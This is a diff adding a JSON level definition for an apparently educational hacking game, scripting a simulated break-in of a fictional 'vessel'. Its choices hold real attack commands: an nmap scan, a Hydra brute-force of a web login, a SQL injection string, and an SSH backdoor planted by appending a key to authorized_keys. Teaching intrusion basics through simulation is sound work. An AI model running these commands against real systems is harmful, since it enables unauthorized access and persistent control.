@@ -1,0 +1,229 @@
+{
+  "machineId": "beginner_hydra",
+
+  "ship": {
+    "name": "Unknown Vessel #001",
+    "description": "A beginner target running a vulnerable Apache web portal with SSH.",
+    "tier": "Tier1_Easy",
+    "color": "#CC3333",
+    "hackedColor": "#33CCCC",
+    "spawnWeight": 1.0,
+    "regionTags": ["tutorial", "beginner", "web"],
+    "discoveryRange": 8.0,
+    "hackRange": 4.0,
+    "fleetDiscoveryBonus": 3.0
+  },
+
+  "blueprint": {
+    "moneyReward": 150.0,
+    "discoveryRangeBonus": 5.0,
+    "difficultyRating": 1,
+    "flavorText": "A standard beginner target. Apache portal, SSH backdoor, Hydra-vulnerable login."
+  },
+
+  "tools": [
+    { "key": "nmap",        "category": "Recon",         "baseCost": 0, "baseTime": 30, "defaultUnlocked": true },
+    { "key": "curl",        "category": "Enumeration",   "baseCost": 0, "baseTime": 5,  "defaultUnlocked": true },
+    { "key": "hydra",       "category": "Exploitation",  "baseCost": 0, "baseTime": 45, "defaultUnlocked": true },
+    { "key": "ssh_backdoor","category": "Persistence",   "baseCost": 0, "baseTime": 8,  "defaultUnlocked": true }
+  ],
+
+  "stages": [
+    {
+      "phase": "Recon",
+      "introText": "Intercepting transmission from {TARGET_IP}...\nBegin reconnaissance.",
+      "completionText": "Recon complete. Ports 22 (SSH) and 80 (HTTP) confirmed.",
+      "failureText": "Stage failed. Retrying...",
+      "canRetry": true,
+      "rootNode": "nmap_root",
+      "nodes": [
+        {
+          "id": "nmap_root",
+          "prompt": "You detect an unknown vessel broadcasting on {TARGET_IP}. How do you begin?",
+          "simulatedOutput": "Starting Nmap 7.94 ( https://nmap.org )\nNmap scan report for {TARGET_IP}\nHost is up (0.018s latency).\nNot shown: 998 filtered tcp ports (no-response)\n\nPORT   STATE SERVICE VERSION\n22/tcp open  ssh     OpenSSH 7.4 (protocol 2.0)\n80/tcp open  http    Apache httpd 2.4.6 ((CentOS) PHP/5.4.16)\n|_http-title: Admin Portal\n\nNmap done: 1 IP address (1 host up) scanned in 28.41 seconds",
+          "tool": "nmap",
+          "executionTime": 30.0,
+          "successProbability": 1.0,
+          "isTerminal": false,
+          "isSuccess": true,
+          "isDeadEnd": false,
+          "tutorialHint": "Use nmap -sV to enumerate services.",
+          "correctChoiceIndex": 0,
+          "choices": [
+            {
+              "displayText": "nmap - Service version scan",
+              "commandText": "nmap -sV {TARGET_IP}",
+              "nextNode": "",
+              "isCorrectPath": true,
+              "hint": "Service version scan reveals SSH and HTTP."
+            },
+            {
+              "displayText": "ping - Liveness check only",
+              "commandText": "ping -c 4 {TARGET_IP}",
+              "nextNode": "ping_dead_end",
+              "isCorrectPath": false,
+              "hint": "Ping only checks liveness — we need port info."
+            }
+          ]
+        },
+        {
+          "id": "ping_dead_end",
+          "prompt": "ping only shows if the host is alive, not services. Try a full service scan.",
+          "simulatedOutput": "PING {TARGET_IP}: 56 data bytes\n64 bytes from {TARGET_IP}: icmp_seq=0 ttl=64 time=1.2 ms\n\n[!] Host is alive but port scan needed for services.",
+          "tool": "",
+          "executionTime": 3.0,
+          "successProbability": 1.0,
+          "isTerminal": true,
+          "isSuccess": false,
+          "isDeadEnd": false,
+          "tutorialHint": "",
+          "correctChoiceIndex": -1,
+          "choices": []
+        }
+      ]
+    },
+
+    {
+      "phase": "Enumeration",
+      "introText": "Port 80 detected. Enumerate the web service.",
+      "completionText": "Enumeration complete. Login form at /login — no rate limiting, no CSRF.",
+      "failureText": "Stage failed. Retrying...",
+      "canRetry": true,
+      "rootNode": "enum_root",
+      "nodes": [
+        {
+          "id": "enum_root",
+          "prompt": "Port 80 is open. What do you investigate first?",
+          "simulatedOutput": "$ curl -sv http://{TARGET_IP}/\n* Connected to {TARGET_IP} port 80\n< HTTP/1.1 200 OK\n< Server: Apache/2.4.6\n\n[RESPONSE BODY]\nPage Title  : Admin Portal\nForm action : POST /login\nFields      : user (text), pass (password)\n\n[+] Login form found at http://{TARGET_IP}/login\n[+] No rate limiting detected\n[+] No CSRF token found",
+          "tool": "curl",
+          "executionTime": 5.0,
+          "successProbability": 1.0,
+          "isTerminal": false,
+          "isSuccess": true,
+          "isDeadEnd": false,
+          "tutorialHint": "Browse the web service to find the login form.",
+          "correctChoiceIndex": 0,
+          "screenshots": ["_Project/Machines/Screenshots/beginner_hydra/admin_portal.png"],
+          "choices": [
+            {
+              "displayText": "curl - Enumerate HTTP service",
+              "commandText": "curl -sv http://{TARGET_IP}/",
+              "nextNode": "",
+              "isCorrectPath": true,
+              "hint": "Always enumerate the HTTP service first."
+            },
+            {
+              "displayText": "Skip enumeration — go straight to exploit",
+              "commandText": "# skipping enum",
+              "nextNode": "enum_skip_dead_end",
+              "isCorrectPath": false,
+              "hint": "Enumeration reveals what to attack."
+            }
+          ]
+        },
+        {
+          "id": "enum_skip_dead_end",
+          "prompt": "Without enumeration you don't know the target. Go back and investigate port 80.",
+          "simulatedOutput": "[!] No target identified. Enumeration is required before exploitation.",
+          "tool": "",
+          "executionTime": 1.0,
+          "successProbability": 1.0,
+          "isTerminal": true,
+          "isSuccess": false,
+          "isDeadEnd": true,
+          "tutorialHint": "",
+          "correctChoiceIndex": -1,
+          "choices": []
+        }
+      ]
+    },
+
+    {
+      "phase": "Exploitation",
+      "introText": "Login form found at /login with no lockout. Time to exploit.",
+      "completionText": "Credentials found: admin:password123 — access granted.",
+      "failureText": "Exploitation failed. Retrying...",
+      "canRetry": true,
+      "rootNode": "exploit_root",
+      "nodes": [
+        {
+          "id": "exploit_root",
+          "prompt": "A login form with no lockout. How do you attack it?",
+          "simulatedOutput": "Hydra v9.5 (c) 2023 by van Hauser/THC\n\n[DATA] attacking http-post-form://{TARGET_IP}/login\n[STATUS] 400 tries completed...\n[STATUS] 800 tries completed...\n[80][http-post-form] host: {TARGET_IP}   login: admin   password: password123\n1 of 1 target successfully completed\n\nHydra finished.",
+          "tool": "hydra",
+          "executionTime": 45.0,
+          "successProbability": 1.0,
+          "isTerminal": false,
+          "isSuccess": true,
+          "isDeadEnd": false,
+          "tutorialHint": "Use Hydra to brute-force the login form.",
+          "correctChoiceIndex": 0,
+          "screenshots": ["_Project/Machines/Screenshots/beginner_hydra/hydra_output.png"],
+          "choices": [
+            {
+              "displayText": "Hydra - Brute force HTTP login",
+              "commandText": "hydra -l admin -P /wordlists/common.txt {TARGET_IP} http-post-form '/login:user=^USER^&pass=^PASS^:F=incorrect'",
+              "nextNode": "",
+              "isCorrectPath": true,
+              "hint": "Brute-force with common passwords. Admin is a common username."
+            },
+            {
+              "displayText": "Try SQL injection: ' OR '1'='1",
+              "commandText": "# testing sqli",
+              "nextNode": "sqli_dead_end",
+              "isCorrectPath": false,
+              "hint": "SQL injection requires a database backend — not applicable here."
+            }
+          ]
+        },
+        {
+          "id": "sqli_dead_end",
+          "prompt": "SQL injection failed — the backend doesn't use a SQL query here.",
+          "simulatedOutput": "[!] SQL injection attempt failed.\nError: invalid input syntax\n[!] Target does not appear to use a SQL query for authentication.",
+          "tool": "",
+          "executionTime": 2.0,
+          "successProbability": 1.0,
+          "isTerminal": true,
+          "isSuccess": false,
+          "isDeadEnd": true,
+          "tutorialHint": "",
+          "correctChoiceIndex": -1,
+          "choices": []
+        }
+      ]
+    },
+
+    {
+      "phase": "Persistence",
+      "introText": "Credentials obtained: admin:password123. Establish persistence.",
+      "completionText": "SSH backdoor installed. Persistent access to {TARGET_IP} established.",
+      "failureText": "Persistence failed. Retrying...",
+      "canRetry": true,
+      "rootNode": "persist_root",
+      "nodes": [
+        {
+          "id": "persist_root",
+          "prompt": "You're in as admin. Install persistence to maintain access.",
+          "simulatedOutput": "$ ssh admin@{TARGET_IP}\nadmin@{TARGET_IP}'s password: password123\n\n[admin@target ~]$ mkdir -p ~/.ssh && chmod 700 ~/.ssh\n[admin@target ~]$ echo 'ssh-rsa AAAAB3Nz...cyberspace' >> ~/.ssh/authorized_keys\n[admin@target ~]$ chmod 600 ~/.ssh/authorized_keys\n\n[+] SSH backdoor installed successfully\n[+] Persistent access established to {TARGET_IP}\n[+] Reconnect anytime: ssh -i ~/.ssh/id_cyberspace admin@{TARGET_IP}",
+          "tool": "ssh_backdoor",
+          "executionTime": 8.0,
+          "successProbability": 1.0,
+          "isTerminal": false,
+          "isSuccess": true,
+          "isDeadEnd": false,
+          "tutorialHint": "Install an SSH backdoor for persistent access.",
+          "correctChoiceIndex": 0,
+          "choices": [
+            {
+              "displayText": "Install SSH backdoor (authorized_keys)",
+              "commandText": "echo 'ssh-rsa AAAA...cyberspace' >> ~/.ssh/authorized_keys",
+              "nextNode": "",
+              "isCorrectPath": true,
+              "hint": "SSH keys persist across reboots."
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
